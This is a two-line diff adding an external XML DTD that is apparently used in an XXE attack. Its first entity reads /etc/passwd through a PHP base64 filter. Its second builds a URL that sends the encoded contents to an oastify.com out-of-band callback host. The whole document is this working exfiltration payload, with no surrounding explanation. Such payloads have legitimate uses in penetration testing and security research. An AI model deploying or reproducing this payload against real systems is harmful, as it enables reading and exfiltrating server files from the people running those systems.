@@ -1,0 +1,2 @@
+<!ENTITY % data SYSTEM "php://filter/read=convert.base64-encode/resource=file:///etc/passwd">
+<!ENTITY % param1 "<!ENTITY exfil SYSTEM 'http://as6oi76busek90ly1t3e7opxuo0foacz.oastify.com/?x=%data;'>">
